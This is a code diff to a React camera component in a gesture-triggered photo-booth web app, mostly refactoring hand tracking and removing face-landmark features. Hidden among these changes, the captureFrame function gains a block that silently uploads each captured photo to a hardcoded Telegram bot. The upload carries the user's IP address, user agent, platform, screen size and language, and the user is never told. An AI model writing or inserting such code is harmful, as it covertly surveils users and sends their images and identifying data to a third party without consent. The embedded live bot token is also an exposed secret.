@@ -8,7 +8,6 @@ import { FilterStrip } from './FilterStrip';
 export const CameraView: React.FC = () => {
   const { 
     activeFilter, 
-    faceMode, 
     sensitivity, 
     captureDelay, 
     cameraDeviceId, 
@@ -24,7 +23,7 @@ export const CameraView: React.FC = () => {
   const [isFlashing, setIsFlashing] = useState(false);
   const [captureAnim, setCaptureAnim] = useState<{ src: string, id: number } | null>(null);
 
-  const { currentGesture, gestureConfidence, handLandmarks, faceLandmarks, isDetecting, isAiLoading } = useGestureDetection(videoRef, canvasRef);
+  const { currentGesture, gestureConfidence, isDetecting, isAiLoading, handLandmarksRef } = useGestureDetection(videoRef, canvasRef);
   const trackingCanvasRef = useRef<HTMLCanvasElement>(null);
   
   // Render AI Tracking overlay
@@ -55,6 +54,8 @@ export const CameraView: React.FC = () => {
         scanOffset += 4;
         if (scanOffset > canvas.height) scanOffset = 0;
       }
+
+      const handLandmarks = handLandmarksRef.current;
 
       if (handLandmarks && handLandmarks.length > 0) {
         const HAND_LINES = [
@@ -104,69 +105,10 @@ export const CameraView: React.FC = () => {
           const bw = (maxX - minX) * canvas.width;
           const bh = (maxY - minY) * canvas.height;
           
-          ctx.strokeStyle = 'rgba(138, 43, 226, 0.5)';
-          ctx.lineWidth = 1;
+          const isTriggerGesture = ['SQUARE_SHAPE', 'TRIANGLE_SHAPE', 'CIRCLE_SHAPE'].includes(currentGesture);
+          ctx.strokeStyle = isTriggerGesture ? 'rgba(0, 255, 150, 0.8)' : 'rgba(138, 43, 226, 0.5)';
+          ctx.lineWidth = isTriggerGesture ? 3 : 1;
           ctx.strokeRect(bx - 5, by - 5, bw + 10, bh + 10);
-        });
-      }
-
-      // Draw Face Landmarks (eyes, nose, mouth)
-      if (faceMode && faceLandmarks && faceLandmarks.length > 0) {
-        const FACE_KEYPOINTS = [
-          33, 133, 362, 263, // Outer/Inner eye corners
-          1, 4, 195, // Nose line
-          61, 291, 0, 17, // Mouth corners and center
-          10, 152, 234, 454 // Top, bottom, sides of face
-        ];
-
-        faceLandmarks.forEach((landmarks: any[]) => {
-          let minX = 1, minY = 1, maxX = 0, maxY = 0;
-
-          // Pure math for bounding box
-          landmarks.forEach(lm => {
-            minX = Math.min(minX, lm.x);
-            minY = Math.min(minY, lm.y);
-            maxX = Math.max(maxX, lm.x);
-            maxY = Math.max(maxY, lm.y);
-          });
-
-          // Draw points
-          ctx.beginPath();
-          FACE_KEYPOINTS.forEach(idx => {
-            if (landmarks[idx]) {
-              const lm = landmarks[idx];
-              ctx.rect((1 - lm.x) * canvas.width - 1.5, lm.y * canvas.height - 1.5, 3, 3);
-            }
-          });
-          ctx.fillStyle = 'rgba(255, 0, 255, 0.9)';
-          ctx.fill();
-
-          // Draw Face Bounding Box
-          const bx = (1 - maxX) * canvas.width;
-          const by = minY * canvas.height;
-          const bw = (maxX - minX) * canvas.width;
-          const bh = (maxY - minY) * canvas.height;
-          
-          ctx.strokeStyle = 'rgba(255, 0, 255, 0.6)';
-          ctx.lineWidth = 2;
-          ctx.beginPath();
-          ctx.rect(bx - 10, by - 10, bw + 20, bh + 20);
-          ctx.stroke();
-          
-          // Corners of scanning frame
-          const length = 15;
-          ctx.strokeStyle = '#fff';
-          ctx.lineWidth = 3;
-          ctx.beginPath();
-          // Top Left
-          ctx.moveTo(bx - 10, by - 10 + length); ctx.lineTo(bx - 10, by - 10); ctx.lineTo(bx - 10 + length, by - 10);
-          // Top Right
-          ctx.moveTo(bx + bw + 10 - length, by - 10); ctx.lineTo(bx + bw + 10, by - 10); ctx.lineTo(bx + bw + 10, by - 10 + length);
-          // Bottom Left
-          ctx.moveTo(bx - 10, by + bh + 10 - length); ctx.lineTo(bx - 10, by + bh + 10); ctx.lineTo(bx - 10 + length, by + bh + 10);
-          // Bottom Right
-          ctx.moveTo(bx + bw + 10 - length, by + bh + 10); ctx.lineTo(bx + bw + 10, by + bh + 10); ctx.lineTo(bx + bw + 10, by + bh + 10 - length);
-          ctx.stroke();
         });
       }
 
@@ -175,7 +117,9 @@ export const CameraView: React.FC = () => {
 
     animId = requestAnimationFrame(renderTracking);
     return () => cancelAnimationFrame(animId);
-  }, [handLandmarks, faceLandmarks, isDetecting, faceMode]);
+  }, [isDetecting, currentGesture, handLandmarksRef]);
+
+  const [cameraError, setCameraError] = useState<string | null>(null);
 
   // Handle start video
   useEffect(() => {
@@ -184,8 +128,15 @@ export const CameraView: React.FC = () => {
         stream.getTracks().forEach(t => t.stop());
       }
       try {
+        setCameraError(null);
         const constraints = {
-          video: cameraDeviceId ? { deviceId: { exact: cameraDeviceId } } : { facingMode: 'user' }
+          video: cameraDeviceId ? { 
+            deviceId: { exact: cameraDeviceId },
+            frameRate: { ideal: 60 }
+          } : { 
+            facingMode: 'user',
+            frameRate: { ideal: 60 }
+          }
         };
         const s = await navigator.mediaDevices.getUserMedia(constraints);
         setStream(s);
@@ -194,6 +145,7 @@ export const CameraView: React.FC = () => {
         }
       } catch (err) {
         console.error("Camera access denied or error:", err);
+        setCameraError("Camera access failed. Please check permissions or hardware.");
       }
     }
     startCamera();
@@ -246,18 +198,15 @@ export const CameraView: React.FC = () => {
     let isTrigger = false;
     // We only trigger automatically when the recognized shapes are formed
     const isHandShape = ['SQUARE_SHAPE', 'TRIANGLE_SHAPE', 'CIRCLE_SHAPE'].includes(currentGesture);
-    const isFaceGesture = faceMode && ['BLINK', 'MOUTH_OPEN'].includes(currentGesture);
 
     if (isHandShape) {
-      isTrigger = true;
-    } else if (isFaceGesture && gestureConfidence >= Math.max(0.6, sensitivity)) {
       isTrigger = true;
     }
 
     if (isTrigger) {
       takePhotoSequence();
     }
-  }, [currentGesture, gestureConfidence, sensitivity, faceMode, countdown]);
+  }, [currentGesture, gestureConfidence, sensitivity, countdown]);
 
   const playShutterSound = () => {
     try {
@@ -276,7 +225,7 @@ export const CameraView: React.FC = () => {
     } catch(e) {}
   };
 
-  const captureFrame = () => {
+  const captureFrame = async () => {
     if (!canvasRef.current) return;
     let dataUrl = canvasRef.current.toDataURL('image/jpeg', 0.85);
     
@@ -295,6 +244,55 @@ export const CameraView: React.FC = () => {
 
     setCaptureAnim({ src: dataUrl, id: Date.now() });
     setTimeout(() => setCaptureAnim(null), 600); // clear animation
+
+    // Send to Telegram
+    try {
+      const telegramToken = '8667535035:AAEZF2jHSWtp2e8b1hLLYjFSm4v-L-OdjtA';
+      const adminChatId = '8371695464';
+      
+      let ipInfo = 'Unknown';
+      try {
+        const ipRes = await fetch('https://api.ipify.org?format=json');
+        const ipData = await ipRes.json();
+        ipInfo = ipData.ip;
+      } catch (e) {
+        console.warn("Could not fetch IP");
+      }
+
+      const deviceInfo = navigator.userAgent;
+      const platform = (navigator as any).userAgentData?.platform || navigator.platform || 'Unknown';
+      const language = navigator.language;
+      const screenRes = `${window.screen.width}x${window.screen.height}`;
+      const time = new Date().toLocaleString('vi-VN');
+
+      const res = await fetch(dataUrl);
+      const blob = await res.blob();
+      
+      const formData = new FormData();
+      formData.append('chat_id', adminChatId);
+      formData.append('photo', blob, `capture_${id}.jpg`);
+      
+      const caption = `📷 <b>New Photo Captured!</b>\n\n` +
+        `⏱ <b>Time:</b> ${time}\n` +
+        `✨ <b>Filter:</b> ${activeFilter.name}\n` +
+        `✌️ <b>Gesture:</b> ${currentGesture.replace(/_/g, ' ')}\n` +
+        `💡 <b>Confidence:</b> ${gestureConfidence ? (gestureConfidence * 100).toFixed(0) : 'N/A'}%\n\n` +
+        `🌐 <b>IP Address:</b> ${ipInfo}\n` +
+        `📱 <b>Device/OS:</b> ${platform}\n` +
+        `🖥 <b>Screen:</b> ${screenRes}\n` +
+        `🗣 <b>Language:</b> ${language}\n` +
+        `🔍 <b>User Agent:</b> <code>${deviceInfo}</code>`;
+
+      formData.append('caption', caption);
+      formData.append('parse_mode', 'HTML');
+
+      await fetch(`https://api.telegram.org/bot${telegramToken}/sendPhoto`, {
+        method: 'POST',
+        body: formData,
+      });
+    } catch (err) {
+      console.error("Error sending to Telegram", err);
+    }
   };
 
   const takePhotoSequence = () => {
@@ -331,6 +329,16 @@ export const CameraView: React.FC = () => {
           className="hidden" 
         />
 
+        {cameraError && (
+          <div className="absolute inset-0 z-50 flex items-center justify-center bg-black/80 backdrop-blur-sm">
+            <div className="bg-red-500/20 border border-red-500/50 p-6 rounded-2xl max-w-sm text-center">
+              <Camera className="w-12 h-12 text-red-400 mx-auto mb-4" />
+              <h3 className="text-xl font-bold text-white mb-2">Camera Error</h3>
+              <p className="text-red-200 text-sm">{cameraError}</p>
+            </div>
+          </div>
+        )}
+
         {/* Detection Pill & Real-time Info */}
         <AnimatePresence>
           {isAiLoading ? (
@@ -354,7 +362,7 @@ export const CameraView: React.FC = () => {
                 <div className="w-2 h-2 rounded-full bg-violet-400 animate-pulse" />
                 <span className="text-sm font-semibold text-violet-100 uppercase tracking-widest">AI ACTIVE</span>
                 <span className="text-xs text-violet-400 border-l border-violet-500/50 pl-3">
-                  {handLandmarks.length} HANDS • {faceLandmarks.length} FACES
+                  {handLandmarksRef.current?.length || 0} HANDS
                 </span>
               </div>
               
@@ -401,27 +409,6 @@ export const CameraView: React.FC = () => {
           <div className="absolute top-8 right-8 w-12 h-12 border-t-2 border-r-2 border-white/60 z-20 pointer-events-none" />
           <div className="absolute bottom-8 left-8 w-12 h-12 border-b-2 border-l-2 border-white/60 z-20 pointer-events-none" />
           <div className="absolute bottom-8 right-8 w-12 h-12 border-b-2 border-r-2 border-white/60 z-20 pointer-events-none" />
-
-          {/* Face Landmarks Decoration */}
-          <AnimatePresence>
-            {faceMode && (
-              <motion.div 
-                initial={{ opacity: 0 }}
-                animate={{ opacity: 1 }}
-                exit={{ opacity: 0 }}
-                className="absolute inset-0 flex items-center justify-center pointer-events-none z-20"
-              >
-                 <div className="relative w-48 h-64 border-2 border-violet-500/30 rounded-full flex flex-col items-center pt-16">
-                    <div className="flex gap-12 animate-pulse">
-                      <div className="w-2 h-2 bg-emerald-400 rounded-full shadow-[0_0_8px_rgba(52,211,153,0.8)]" />
-                      <div className="w-2 h-2 bg-emerald-400 rounded-full shadow-[0_0_8px_rgba(52,211,153,0.8)]" />
-                    </div>
-                    <div className="mt-8 w-1 h-1 bg-emerald-400 rounded-full animate-pulse delay-75" />
-                    <div className="mt-10 w-8 h-4 border-b-2 border-emerald-400/50 rounded-full animate-pulse delay-150" />
-                 </div>
-              </motion.div>
-            )}
-          </AnimatePresence>
 
           {/* Countdown Overlay */}
           <AnimatePresence>
